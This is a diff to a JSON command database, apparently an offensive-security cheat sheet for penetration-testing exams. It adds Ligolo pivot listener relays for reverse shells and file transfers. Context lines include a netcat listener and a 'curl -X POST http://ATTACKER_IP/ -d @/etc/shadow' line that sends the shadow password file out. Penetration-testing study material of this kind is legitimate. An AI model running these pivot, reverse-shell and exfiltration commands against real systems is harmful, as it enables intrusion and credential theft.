@@ -17597,7 +17597,10 @@
     "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
     "workflow": true,
     "section": "KALI",
-    "route": "evil-winrm"
+    "route": [
+     "evil-winrm",
+     "Rev shell (cmd)"
+    ]
    },
    {
     "cmd": "sudo rlwrap nc -lvnp 443",
@@ -20765,6 +20768,12 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444 --tcp",
+    "explanation": "For an internal target behind Ligolo, select the agent on the target network and relay port 4444 from the pivot host to the Kali listener. Use the pivot host’s internal IP in the target-side transfer command.",
+    "workflow": true,
+    "section": "DUMP"
+   },
    {
     "cmd": "sudo -i",
     "explanation": "Root from the user you logged in as, when sudo -l showed (ALL). Limited sudo rights are an escalation - work them on the Linux PE tab first",
@@ -26337,6 +26346,16 @@
   "interpretation": "Almost everything here pulls from Kali to the target, which is the direction exam networks allow; scp is the exception and it needs credentials and inbound SSH. Decide by what the target has and what the network permits, and use your own HTTP server log as the diagnostic: no request logged means egress or the wrong address, a logged request with no file on the target means a write problem. The write problems are the ones people miss — /tmp is sometimes mounted noexec, so a downloaded tool refuses to run even though the transfer worked, and /dev/shm or the user's home directory is the usual fix. Remember chmod +x, since nothing in the transfer sets it. Use port 80 or 443 if 8080 is blocked, and prefer HTTP over the netcat method whenever you can, because netcat gives you no indication of whether the file arrived whole.",
   "alternatives": [
    {
+    "cmd": "listener_add --addr 0.0.0.0:80 --to 127.0.0.1:80 --tcp",
+    "explanation": "For an internal target behind Ligolo, select the agent on the target network and relay port 80 from the pivot host to the Kali listener. Use the pivot host’s internal IP in the target-side transfer command.",
+    "workflow": true
+   },
+   {
+    "cmd": "listener_add --addr 0.0.0.0:9001 --to 127.0.0.1:9001 --tcp",
+    "explanation": "For an internal target behind Ligolo, select the agent on the target network and relay port 9001 from the pivot host to the Kali listener. Use the pivot host’s internal IP in the target-side transfer command.",
+    "workflow": true
+   },
+   {
     "cmd": "markserve serve --port 80 --upload",
     "explanation": "Your own transfer hub: serves ~/evil, takes uploads, logs each transfer. markserve cheatsheet prints the fetch one-liner per OS with your IP in it"
    },
@@ -26593,6 +26612,11 @@
   "expected": "The netcat listener prints a connection from the target and then exits with the file written locally. The HTTP POST shows up in whatever is listening on your side — a request with the file contents in the body. A received file of zero or unexpected size means the transfer failed, and netcat will not tell you that itself.",
   "interpretation": "Direction is the whole decision. Outbound from the target to your Kali is the path that usually survives, which is why the netcat pair and the HTTP POST are the practical options and running a server on the target is the one to try last. Order matters for the pair: the listener goes up first, or the send fails with nothing to show for it. The trap in the POST line is on your side — Python's built-in HTTP server rejects POST with a 501, so a transfer that \"ran\" can have gone nowhere unless something that accepts a body was listening. Verify everything by size, because none of these methods confirms delivery. For small, high-value secrets, printing base64 to the terminal and copying it is often the fastest and most reliable route of all, since it needs no network path at all; for anything large it is the worst option, because wrapped or truncated text corrupts the result quietly.",
   "alternatives": [
+   {
+    "cmd": "listener_add --addr 0.0.0.0:9001 --to 127.0.0.1:9001 --tcp",
+    "explanation": "For an internal target behind Ligolo, select the agent on the target network and relay port 9001 from the pivot host to the Kali listener. Use the pivot host’s internal IP in the target-side transfer command.",
+    "workflow": true
+   },
    {
     "cmd": "curl -X POST http://ATTACKER_IP/ -d @/etc/shadow",
     "explanation": "Runs on the TARGET. HTTP POST with the file in the request body, for when raw TCP is blocked but HTTP is not",
